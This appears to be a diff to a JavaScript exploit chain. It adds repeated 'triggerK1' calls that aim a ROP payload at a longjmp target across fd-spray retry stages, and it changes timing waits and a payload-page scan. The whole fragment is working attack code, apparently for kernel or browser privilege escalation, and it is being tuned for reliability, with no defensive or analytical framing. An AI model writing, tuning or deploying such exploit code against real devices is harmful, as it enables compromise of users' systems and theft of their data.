@@ -3518,6 +3518,8 @@ return;
       p12fdMaxK = 12;
       p12fdMaxFd = 0x1000;
       p12WaitNs = 50000000;
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12WaitNs = P12_WAIT_NS;
     }
     if (p12fdRetryStage === 1) {
       p12_setup_gpu_copy(p12fdPageVa(0), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
@@ -4853,6 +4855,8 @@ return;
       p12fdMaxK = 24;
       p12fdMaxFd = 0x2000;
       p12WaitNs = 50000000;
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12WaitNs = P12_WAIT_NS;
     }
     if (p12fdRetryStage === 2) {
       p12_setup_gpu_copy(p12fdPageVa(0), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
@@ -6135,7 +6139,11 @@ return;
       p12fdAll[255] = p12fdScan();
     }
     if (p12fdRetryStage === 2) probePost('p12fd-retry2-scan', 'payPages=' + p12fdPayCount());
-    if (p12fdRetryStage > 0) p12WaitNs = P12_WAIT_NS;
+    if (p12fdRetryStage > 0) {
+      p12WaitNs = 100000000;
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12WaitNs = P12_WAIT_NS;
+    }
     const p12fdPayIdx = p12fdAll.map((s, i) => (s.pays > 0 ? i : -1)).filter((i) => i >= 0);
     const p12fdPgSum = p12fdPayIdx.length
       ? p12fdPayIdx.map((i) => `p${i}=${p12fdAll[i].pays}/${p12fdAll[i].ptrs}/${p12fdAll[i].nz.toString(16)}/${p12fdAll[i].qoff8.toString(16)}`).join(',')
